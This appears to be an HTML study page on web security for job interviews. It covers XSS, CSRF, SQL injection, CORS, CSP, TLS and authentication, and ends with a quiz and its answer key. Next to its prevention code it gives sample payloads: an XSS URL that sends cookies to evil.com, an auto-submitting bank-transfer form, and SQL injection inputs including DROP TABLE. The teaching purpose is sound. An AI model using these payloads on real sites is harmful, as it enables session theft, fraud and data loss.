@@ -1,0 +1,316 @@
+<style>
+  body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; max-width: 900px; margin: 0 auto; padding: 20px; line-height: 1.7; color: #222; }
+  h1 { color: #1a237e; border-bottom: 3px solid #1a237e; padding-bottom: 10px; }
+  h2 { color: #283593; margin-top: 2em; }
+  h3 { color: #3949ab; }
+  table { border-collapse: collapse; width: 100%; margin: 1em 0; }
+  th, td { border: 1px solid #bbb; padding: 8px 12px; text-align: left; }
+  th { background: #c5cae9; color: #1a237e; }
+  tr:nth-child(even) { background: #f5f5f5; }
+  code { background: #eceff1; padding: 2px 6px; border-radius: 3px; font-size: 0.95em; }
+  pre { background: #263238; color: #eeffff; padding: 16px; border-radius: 8px; overflow-x: auto; font-size: 0.95em; line-height: 1.5; }
+  .tip { background: #e8f5e9; padding: 12px 16px; border-left: 4px solid #2e7d32; margin: 1em 0; }
+  .warning { background: #fff3e0; padding: 12px 16px; border-left: 4px solid #e65100; margin: 1em 0; }
+  .example { background: #e3f2fd; padding: 12px 16px; border-left: 4px solid #1565c0; margin: 1em 0; }
+</style>
+<article>
+  <h1>Web Security for Interviews</h1>
+
+  <h2>1. Cross-Site Scripting (XSS)</h2>
+  <p>XSS attacks inject malicious scripts into web pages viewed by other users. The attacker's script runs in the victim's browser with the same privileges as the legitimate page.</p>
+
+  <h3>Types of XSS</h3>
+  <table>
+    <tr><th>Type</th><th>How It Works</th><th>Persistence</th><th>Example</th></tr>
+    <tr><td><strong>Stored (Persistent)</strong></td><td>Malicious script saved in database, served to all users</td><td>Permanent</td><td>Forum comment with script tag</td></tr>
+    <tr><td><strong>Reflected</strong></td><td>Script included in URL, reflected in response</td><td>Per-request</td><td>Search query: <code>?q=&lt;script&gt;alert(1)&lt;/script&gt;</code></td></tr>
+    <tr><td><strong>DOM-based</strong></td><td>Client-side JS writes untrusted data to DOM</td><td>Per-request</td><td><code>document.innerHTML = location.hash</code></td></tr>
+  </table>
+
+  <h3>XSS Attack Example</h3>
+  <pre>// Vulnerable code: directly inserting user input into DOM
+const name = new URLSearchParams(location.search).get('name');
+document.getElementById('greeting').innerHTML = `Hello, ${name}!`;
+
+// Attack URL:
+// https://example.com?name=&lt;img src=x onerror="document.location='https://evil.com/steal?cookie='+document.cookie"&gt;
+
+// The attacker's script can:
+// - Steal cookies and session tokens
+// - Redirect users to phishing sites
+// - Modify page content (fake login forms)
+// - Keylog user input</pre>
+
+  <h3>Prevention</h3>
+  <pre>// 1. Escape output (context-aware encoding)
+function escapeHTML(str) {
+  return str.replace(/[&amp;&lt;&gt;"']/g, char =&gt; ({
+    '&amp;': '&amp;amp;', '&lt;': '&amp;lt;', '&gt;': '&amp;gt;',
+    '"': '&amp;quot;', "'": '&amp;#39;'
+  }[char]));
+}
+
+// 2. Use textContent instead of innerHTML
+element.textContent = userInput; // Safe: treats as plain text
+
+// 3. Content Security Policy header
+Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'
+
+// 4. Use framework auto-escaping (React, Angular, Vue all escape by default)
+// React: &lt;div&gt;{userInput}&lt;/div&gt; -- safe! Auto-escaped.
+// React danger: &lt;div dangerouslySetInnerHTML={{__html: userInput}} /&gt; -- UNSAFE!
+
+// 5. HttpOnly cookies (prevents JS access)
+Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Strict</pre>
+
+  <h2>2. Cross-Site Request Forgery (CSRF)</h2>
+  <p>CSRF tricks a logged-in user's browser into making unwanted requests to a site where they're authenticated. The browser automatically includes cookies.</p>
+
+  <div class="example">
+    <strong>Attack Scenario:</strong> You're logged into your bank. You visit a malicious page that contains:
+    <pre>&lt;img src="https://bank.com/transfer?to=attacker&amp;amount=10000" /&gt;
+&lt;!-- Or a hidden form that auto-submits --&gt;
+&lt;form action="https://bank.com/transfer" method="POST"&gt;
+  &lt;input type="hidden" name="to" value="attacker" /&gt;
+  &lt;input type="hidden" name="amount" value="10000" /&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;</pre>
+    Your browser sends the request WITH your session cookie attached.
+  </div>
+
+  <h3>Prevention</h3>
+  <table>
+    <tr><th>Method</th><th>How It Works</th></tr>
+    <tr><td><strong>CSRF Token</strong></td><td>Server generates unique token per session/request. Include in forms and verify server-side.</td></tr>
+    <tr><td><strong>SameSite Cookies</strong></td><td><code>SameSite=Strict</code> or <code>Lax</code> prevents cookies from being sent on cross-origin requests</td></tr>
+    <tr><td><strong>Check Origin/Referer</strong></td><td>Verify the Origin or Referer header matches your domain</td></tr>
+    <tr><td><strong>Double Submit Cookie</strong></td><td>Send CSRF token in both cookie and request body; compare on server</td></tr>
+  </table>
+
+  <h2>3. SQL Injection</h2>
+  <p>SQL injection inserts malicious SQL code through user input to manipulate database queries.</p>
+
+  <pre>// VULNERABLE: String concatenation
+const query = `SELECT * FROM users WHERE username = '${username}' AND password = '${password}'`;
+
+// Attack input: username = admin' --
+// Resulting query: SELECT * FROM users WHERE username = 'admin' -- ' AND password = ''
+// The -- comments out the password check!
+
+// More dangerous: username = '; DROP TABLE users; --
+// Resulting query: SELECT * FROM users WHERE username = ''; DROP TABLE users; -- '
+
+// SAFE: Parameterized queries (prepared statements)
+// Node.js with pg
+const result = await pool.query(
+  'SELECT * FROM users WHERE username = $1 AND password = $2',
+  [username, password]
+);
+
+// Node.js with mysql2
+const [rows] = await connection.execute(
+  'SELECT * FROM users WHERE username = ? AND password = ?',
+  [username, password]
+);
+
+// ORM (Sequelize, Prisma) -- safe by default
+const user = await User.findOne({ where: { username, password } });</pre>
+
+  <div class="warning">
+    <strong>Key Rule:</strong> NEVER build SQL queries with string concatenation of user input. Always use parameterized queries or an ORM.
+  </div>
+
+  <h2>4. CORS (Cross-Origin Resource Sharing)</h2>
+  <p>CORS is a browser security mechanism that restricts how resources on a web page can be requested from another domain. The <strong>Same-Origin Policy</strong> blocks cross-origin requests by default.</p>
+
+  <h3>How CORS Works</h3>
+  <pre>// Simple request (GET, POST with simple content types)
+// Browser adds Origin header automatically
+Origin: https://frontend.com
+
+// Server responds with CORS headers
+Access-Control-Allow-Origin: https://frontend.com
+Access-Control-Allow-Credentials: true
+
+// Preflight request (for PUT, DELETE, custom headers, etc.)
+// Step 1: Browser sends OPTIONS request
+OPTIONS /api/data HTTP/1.1
+Origin: https://frontend.com
+Access-Control-Request-Method: PUT
+Access-Control-Request-Headers: Content-Type, Authorization
+
+// Step 2: Server responds with allowed methods/headers
+Access-Control-Allow-Origin: https://frontend.com
+Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+Access-Control-Allow-Headers: Content-Type, Authorization
+Access-Control-Max-Age: 86400</pre>
+
+  <h3>Express CORS Configuration</h3>
+  <pre>const cors = require('cors');
+
+// Allow specific origin
+app.use(cors({
+  origin: 'https://frontend.com',
+  methods: ['GET', 'POST', 'PUT', 'DELETE'],
+  allowedHeaders: ['Content-Type', 'Authorization'],
+  credentials: true,  // allow cookies
+  maxAge: 86400       // cache preflight for 24 hours
+}));
+
+// NEVER do this in production:
+app.use(cors({ origin: '*' })); // allows any origin</pre>
+
+  <h2>5. Content Security Policy (CSP)</h2>
+  <p>CSP is an HTTP header that tells the browser which sources of content are allowed. It's the strongest defense against XSS.</p>
+
+  <pre>// Strict CSP
+Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' 'nonce-abc123';
+  style-src 'self' 'unsafe-inline';
+  img-src 'self' data: https://cdn.example.com;
+  connect-src 'self' https://api.example.com;
+  font-src 'self' https://fonts.googleapis.com;
+  frame-ancestors 'none';
+  base-uri 'self';
+  form-action 'self';</pre>
+
+  <h3>CSP Directives</h3>
+  <table>
+    <tr><th>Directive</th><th>Controls</th></tr>
+    <tr><td><code>default-src</code></td><td>Fallback for all resource types</td></tr>
+    <tr><td><code>script-src</code></td><td>JavaScript sources</td></tr>
+    <tr><td><code>style-src</code></td><td>CSS sources</td></tr>
+    <tr><td><code>img-src</code></td><td>Image sources</td></tr>
+    <tr><td><code>connect-src</code></td><td>Fetch, XHR, WebSocket connections</td></tr>
+    <tr><td><code>frame-ancestors</code></td><td>Who can embed this page (replaces X-Frame-Options)</td></tr>
+    <tr><td><code>base-uri</code></td><td>Restricts URLs for <code>&lt;base&gt;</code></td></tr>
+  </table>
+
+  <h2>6. HTTPS and TLS</h2>
+  <h3>TLS Handshake (simplified)</h3>
+  <ol>
+    <li><strong>Client Hello:</strong> Client sends supported TLS versions, cipher suites, random number</li>
+    <li><strong>Server Hello:</strong> Server picks cipher suite, sends certificate and random number</li>
+    <li><strong>Certificate Verification:</strong> Client verifies server's certificate against trusted CAs</li>
+    <li><strong>Key Exchange:</strong> Client and server derive a shared session key (using Diffie-Hellman or RSA)</li>
+    <li><strong>Encrypted Communication:</strong> All data encrypted with symmetric key</li>
+  </ol>
+
+  <h3>Security Headers Checklist</h3>
+  <pre>// Essential security headers
+Strict-Transport-Security: max-age=31536000; includeSubDomains; preload
+Content-Security-Policy: default-src 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+X-XSS-Protection: 0          // Deprecated; use CSP instead
+Referrer-Policy: strict-origin-when-cross-origin
+Permissions-Policy: camera=(), microphone=(), geolocation=()</pre>
+
+  <h2>7. Authentication Best Practices</h2>
+  <table>
+    <tr><th>Practice</th><th>Details</th></tr>
+    <tr><td>Password hashing</td><td>Use bcrypt, scrypt, or Argon2 with salt. NEVER store plaintext or MD5/SHA.</td></tr>
+    <tr><td>Rate limiting</td><td>Limit login attempts (e.g., 5 per minute per IP/account)</td></tr>
+    <tr><td>MFA</td><td>Require multi-factor authentication for sensitive actions</td></tr>
+    <tr><td>Secure cookies</td><td><code>HttpOnly; Secure; SameSite=Strict</code></td></tr>
+    <tr><td>Token rotation</td><td>Short-lived access tokens + refresh tokens</td></tr>
+    <tr><td>Input validation</td><td>Validate and sanitize all input on the server side</td></tr>
+  </table>
+
+  <pre>// Password hashing with bcrypt (Node.js)
+const bcrypt = require('bcrypt');
+const SALT_ROUNDS = 12;
+
+// Registration
+const hash = await bcrypt.hash(password, SALT_ROUNDS);
+await db.query('INSERT INTO users (email, password_hash) VALUES ($1, $2)', [email, hash]);
+
+// Login
+const user = await db.query('SELECT * FROM users WHERE email = $1', [email]);
+const valid = await bcrypt.compare(password, user.password_hash);
+if (!valid) throw new Error('Invalid credentials');</pre>
+
+  <h2>8. OWASP Top 10 Summary</h2>
+  <table>
+    <tr><th>#</th><th>Category</th><th>Key Point</th></tr>
+    <tr><td>1</td><td>Broken Access Control</td><td>Enforce least privilege, deny by default</td></tr>
+    <tr><td>2</td><td>Cryptographic Failures</td><td>Encrypt data at rest and in transit; use strong algorithms</td></tr>
+    <tr><td>3</td><td>Injection</td><td>Use parameterized queries; validate input</td></tr>
+    <tr><td>4</td><td>Insecure Design</td><td>Threat modeling, secure design patterns</td></tr>
+    <tr><td>5</td><td>Security Misconfiguration</td><td>Remove defaults, disable directory listing, update dependencies</td></tr>
+    <tr><td>6</td><td>Vulnerable Components</td><td>Keep dependencies updated; use SCA tools</td></tr>
+    <tr><td>7</td><td>Authentication Failures</td><td>MFA, rate limiting, strong passwords</td></tr>
+    <tr><td>8</td><td>Data Integrity Failures</td><td>Verify software updates, CI/CD security</td></tr>
+    <tr><td>9</td><td>Logging Failures</td><td>Log security events; monitor for breaches</td></tr>
+    <tr><td>10</td><td>SSRF</td><td>Validate and sanitize all URLs; use allowlists</td></tr>
+  </table>
+
+  <script class="quiz-data" type="application/json">
+  {
+    "questions": [
+      {
+        "question": "Which type of XSS attack is permanently stored in the database?",
+        "options": ["Reflected XSS", "DOM-based XSS", "Stored (Persistent) XSS", "Self XSS"],
+        "answer": 2,
+        "explanation": "Stored XSS is saved in the database (e.g., in a forum post) and served to every user who views that content, making it the most dangerous type."
+      },
+      {
+        "question": "What is the primary defense against CSRF attacks?",
+        "options": [
+          "Input validation",
+          "CSRF tokens and SameSite cookies",
+          "Content Security Policy",
+          "HTTPS"
+        ],
+        "answer": 1,
+        "explanation": "CSRF tokens (unique per session/request) and SameSite cookie attribute are the primary defenses. The token proves the request originated from your own site."
+      },
+      {
+        "question": "Which prevents SQL injection?",
+        "options": [
+          "Using string concatenation with escaping",
+          "Parameterized queries (prepared statements)",
+          "Client-side validation",
+          "Using HTTPS"
+        ],
+        "answer": 1,
+        "explanation": "Parameterized queries separate SQL code from data, making it impossible for user input to be interpreted as SQL commands. Client-side validation is easily bypassed."
+      },
+      {
+        "question": "What does the CORS preflight OPTIONS request check?",
+        "options": [
+          "Whether the user is authenticated",
+          "Whether the server allows the requested method, headers, and origin",
+          "Whether HTTPS is enabled",
+          "Whether the response is cached"
+        ],
+        "answer": 1,
+        "explanation": "The preflight request asks the server whether the actual request (with its specific method, headers, and origin) is allowed before the browser sends it."
+      },
+      {
+        "question": "Which password hashing algorithm should you use?",
+        "options": [
+          "MD5",
+          "SHA-256",
+          "bcrypt or Argon2",
+          "Base64 encoding"
+        ],
+        "answer": 2,
+        "explanation": "bcrypt, scrypt, and Argon2 are designed for password hashing with built-in salting and configurable work factors. MD5 and SHA are fast hashes not suitable for passwords. Base64 is encoding, not hashing."
+      },
+      {
+        "question": "What does the Content-Security-Policy `script-src 'self'` directive do?",
+        "options": [
+          "Allows scripts from any source",
+          "Only allows scripts from the same origin as the page",
+          "Blocks all scripts",
+          "Allows inline scripts only"
+        ],
+        "answer": 1,
+        "explanation": "script-src 'self' only permits JavaScript files served from the same origin. It blocks inline scripts, eval(), and scripts from other domains."
+      }
+    ]
+  }
+  </script>
+</article>
